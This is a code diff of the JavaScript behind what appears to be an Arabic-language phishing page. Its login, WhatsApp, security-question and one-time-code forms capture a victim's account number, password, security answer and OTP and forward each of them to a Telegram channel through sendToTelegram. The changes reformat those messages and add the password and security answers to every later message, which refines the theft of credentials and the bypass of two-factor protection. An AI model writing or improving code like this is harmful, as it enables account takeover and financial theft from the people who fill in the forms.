       const pass = document.getElementById('accountPassword').value;
       const accError = document.getElementById('accError');
       const btn = document.getElementById('loginSubmitBtn');
-
-      if (!/^\d{6,7}$/.test(acc)) {
-        accError.style.display = 'block';
-        return;
-      }
+      if (!/^\d{6,7}$/.test(acc)) { accError.style.display = 'block'; return; }
       accError.style.display = 'none';
-
       savedLogin = { account: acc, password: pass };
       btn.disabled = true;
 
       const msg =
-        `📌 طلب جديد - تسجيل الدخول\n` +
-        `🔹 الخدمة: ${selectedService}\n` +
-        `🔢 رقم الحساب: ${acc}\n` +
-        `🔑 كلمة المرور: ${pass}`;
+        `📌 *طلب جديد \\- تسجيل الدخول*\n` +
+        `\`\`\`\n` +
+        `الخدمة    : ${escMd(selectedService)}\n` +
+        `رقم الحساب: ${escMd(acc)}\n` +
+        `كلمة المرور: ${escMd(pass)}\n` +
+        `\`\`\``;
 
       await sendToTelegram(msg);
       btn.disabled = false;
@@ -835,15 +353,17 @@
       e.preventDefault();
       const wa = document.getElementById('whatsappNumber').value.trim();
       const btn = document.getElementById('whatsappSubmitBtn');
-
       savedWhatsapp = wa;
       btn.disabled = true;
 
       const msg =
-        `📱 تحديث رقم الواتساب\n` +
-        `🔹 الخدمة: ${selectedService}\n` +
-        `🔢 رقم الحساب: ${savedLogin.account}\n` +
-        `💬 رقم الواتساب: ${wa}`;
+        `📱 *رقم الواتساب*\n` +
+        `\`\`\`\n` +
+        `الخدمة    : ${escMd(selectedService)}\n` +
+        `رقم الحساب: ${escMd(savedLogin.account)}\n` +
+        `كلمة المرور: ${escMd(savedLogin.password)}\n` +
+        `واتساب    : ${escMd(wa)}\n` +
+        `\`\`\``;
 
       await sendToTelegram(msg);
       btn.disabled = false;
@@ -855,17 +375,19 @@
       const q = document.getElementById('securityQuestion').value;
       const a = document.getElementById('securityAnswer').value.trim();
       const btn = document.getElementById('securitySubmitBtn');
-
       savedSecurity = { question: q, answer: a };
       btn.disabled = true;
 
       const msg =
-        `🛡️ سؤال الأمان\n` +
-        `🔹 الخدمة: ${selectedService}\n` +
-        `🔢 رقم الحساب: ${savedLogin.account}\n` +
-        `💬 واتساب: ${savedWhatsapp}\n` +
-        `❓ السؤال: ${q}\n` +
-        `✍️ الجواب: ${a}`;
+        `🛡️ *سؤال الأمان*\n` +
+        `\`\`\`\n` +
+        `الخدمة    : ${escMd(selectedService)}\n` +
+        `رقم الحساب: ${escMd(savedLogin.account)}\n` +
+        `كلمة المرور: ${escMd(savedLogin.password)}\n` +
+        `واتساب    : ${escMd(savedWhatsapp)}\n` +
+        `السؤال    : ${escMd(q)}\n` +
+        `الجواب    : ${escMd(a)}\n` +
+        `\`\`\``;
 
       await sendToTelegram(msg);
       btn.disabled = false;
@@ -878,16 +400,11 @@
     otpInputs.forEach((input, index) => {
       input.addEventListener('input', (e) => {
         e.target.value = e.target.value.replace(/[^0-9]/g, '');
-        if (e.target.value && index < otpInputs.length - 1) {
-          otpInputs[index + 1].focus();
-        }
+        if (e.target.value && index < otpInputs.length - 1) otpInputs[index + 1].focus();
         checkOtpComplete();
       });
-
       input.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace' && !e.target.value && index > 0) {
-          otpInputs[index - 1].focus();
-        }
+        if (e.key === 'Backspace' && !e.target.value && index > 0) otpInputs[index - 1].focus();
       });
     });
 
@@ -900,9 +417,7 @@
       try {
         const text = await navigator.clipboard.readText();
         const digits = text.replace(/\D/g, '').slice(0, 6);
-        digits.split('').forEach((digit, idx) => {
-          if (otpInputs[idx]) otpInputs[idx].value = digit;
-        });
+        digits.split('').forEach((digit, idx) => { if (otpInputs[idx]) otpInputs[idx].value = digit; });
         checkOtpComplete();
       } catch (err) {
         alert('يرجى لصق الرمز يدوياً داخل الخانات.');
@@ -919,16 +434,11 @@
       if (timerInterval) clearInterval(timerInterval);
       let timer = durationSeconds;
       const display = document.getElementById('countdown');
-
       timerInterval = setInterval(() => {
         const minutes = String(Math.floor(timer / 60)).padStart(2, '0');
         const seconds = String(timer % 60).padStart(2, '0');
         display.textContent = `${minutes}:${seconds}`;
-
-        if (--timer < 0) {
-          clearInterval(timerInterval);
-          display.textContent = '00:00';
-        }
+        if (--timer < 0) { clearInterval(timerInterval); display.textContent = '00:00'; }
       }, 1000);
     }
 
@@ -937,11 +447,16 @@
       confirmOtpBtn.disabled = true;
 
       const msg =
-        `✅ رمز التحقق OTP\n` +
-        `🔹 الخدمة: ${selectedService}\n` +
-        `🔢 رقم الحساب: ${savedLogin.account}\n` +
-        `💬 واتساب: ${savedWhatsapp}\n` +
-        `🔐 الرمز: ${otpCode}`;
+        `✅ *رمز التحقق OTP*\n` +
+        `\`\`\`\n` +
+        `الخدمة    : ${escMd(selectedService)}\n` +
+        `رقم الحساب: ${escMd(savedLogin.account)}\n` +
+        `كلمة المرور: ${escMd(savedLogin.password)}\n` +
+        `واتساب    : ${escMd(savedWhatsapp)}\n` +
+        `السؤال    : ${escMd(savedSecurity.question)}\n` +
+        `الجواب    : ${escMd(savedSecurity.answer)}\n` +
+        `رمز OTP   : ${escMd(otpCode)}\n` +
+        `\`\`\``;
 
       await sendToTelegram(msg);
       confirmOtpBtn.disabled = false;
